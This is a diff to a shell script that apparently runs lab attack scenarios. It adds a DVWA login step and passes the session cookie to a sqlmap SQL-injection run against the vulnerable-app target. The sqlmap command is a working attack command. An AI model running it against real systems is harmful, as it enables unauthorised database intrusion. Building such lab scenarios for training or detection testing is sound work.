@@ -8,10 +8,15 @@
 set -euo pipefail
 # shellcheck source=/dev/null
 source "$(dirname "$0")/_common.sh"
+# shellcheck source=/dev/null
+source "$(dirname "$0")/_dvwa.sh"
 
-echo "[S2] SQL injection (sqlmap) ke http://$TARGET/dvwa/"
+dvwa_login
+
+echo "[S2] SQL injection (sqlmap) ke http://$TARGET/vulnerabilities/sqli/"
 timeout 180 sqlmap \
-  -u "http://$TARGET/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  -u "http://$TARGET/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="$DVWA_COOKIE" \
   --batch --flush-session --level 1 --risk 1 \
   --timeout 10 --retries 1 --technique=BEU \
   >/dev/null 2>&1 || true
